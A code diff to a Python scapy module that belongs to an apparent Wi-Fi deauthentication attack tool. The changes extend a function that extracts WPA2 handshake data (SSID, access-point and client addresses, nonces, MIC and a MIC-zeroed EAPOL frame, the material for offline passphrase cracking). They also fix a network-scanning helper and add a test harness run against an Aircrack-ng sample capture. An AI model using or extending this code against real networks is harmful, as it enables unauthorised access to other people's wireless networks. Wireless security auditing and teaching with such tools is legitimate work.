@@ -1,6 +1,6 @@
 import time
 import threading
-from scapy.all import sendp, sniff, Dot11,RadioTap, Dot11, Dot11Deauth,Dot11Beacon,EAPOL
+from scapy.all import rdpcap, sendp, sniff, Dot11,RadioTap, Dot11, Dot11Deauth,Dot11Beacon,EAPOL
 
 
 class deauthentication:
@@ -77,9 +77,9 @@ class deauthentication:
         return self.extract_handshake_data(captured_packets)
 
 
-    def extract_handshake_data(packets):
-
+    def extract_handshake_data(self, packets,with_ssid=True):
         handshake_info = {
+            "ssid": None,
             "ap_mac": None,
             "client_mac": None,
             "anonce": None,      
@@ -88,7 +88,20 @@ class deauthentication:
             "eapol_frame": None  
         }
 
+        if with_ssid:
+            for pkt in packets:
+                if pkt.haslayer(Dot11Beacon):
+                    try:
+                        handshake_info["ssid"] = (
+                            pkt.info.decode("utf-8", errors="ignore")
+                            or "<UKNOWEN>"
+                        )
+                    except Exception:
+                        handshake_info["ssid"] = "<UKNOWEN>"
+                    break
+
         eapol_packets = [pkt for pkt in packets if pkt.haslayer(EAPOL)]
+        print(f"EAPOL packets found: {len(eapol_packets)}")
 
         if len(eapol_packets) < 2:
             raise ValueError("Not enough EAPOL packets captured to extract handshake data.")
@@ -101,12 +114,14 @@ class deauthentication:
             if len(raw_eapol) < 99:
                 continue
 
+            print(len(raw_eapol))
+            print(raw_eapol[5:7].hex())
             key_info = int.from_bytes(raw_eapol[5:7], byteorder="big")
             
             
             has_ack = bool(key_info & 0x0080)
             has_mic = bool(key_info & 0x0100)
-
+            print(f"len={len(raw_eapol)}",f"ack={has_ack}",f"mic={has_mic}")
             if has_ack and not has_mic:
                 handshake_info["ap_mac"] = pkt[Dot11].addr2
                 handshake_info["client_mac"] = pkt[Dot11].addr1
@@ -118,7 +133,7 @@ class deauthentication:
                 
                 zeroed_eapol = raw_eapol[:81] + (b'\x00' * 16) + raw_eapol[97:]
                 handshake_info["eapol_frame"] = zeroed_eapol.hex()
-
+        print(handshake_info)
         return handshake_info
 
 
@@ -130,8 +145,11 @@ def get_macs(iface,scan_time=15):
         if not pkt.haslayer(Dot11):
             return
 
-        stats = pkt[Dot11Beacon].network_stats()
-        channel = stats.get("channel")
+        channel = None
+
+        if pkt.haslayer(Dot11Beacon):
+            stats = pkt[Dot11Beacon].network_stats()
+            channel = stats.get("channel")        
 
         if pkt.type == 0 and pkt.subtype == 8:
             bssid = pkt.addr2
@@ -164,3 +182,31 @@ def get_macs(iface,scan_time=15):
     
     sniff(iface=iface, prn=packet_handler, store=0, timeout=scan_time)
     return networks
+
+
+if __name__ == "__main__":
+    packets = rdpcap("networks\\attacks\\Aircrack-ng\\wpa2-psk-linksys.cap")
+
+    d = deauthentication()
+
+    result = d.extract_handshake_data(packets,with_ssid=True)
+
+    print("\n=== RESULT ===")
+    print(result)
+
+    required = [
+        "ssid",
+        "ap_mac",
+        "client_mac",
+        "anonce",
+        "snonce",
+        "mic",
+        "eapol_frame"]
+
+    for field in required:
+        if result.get(field) is None:
+            print(f"FAILED -> {field}")
+        else:
+            print(f"OK -> {field}")
+
+   
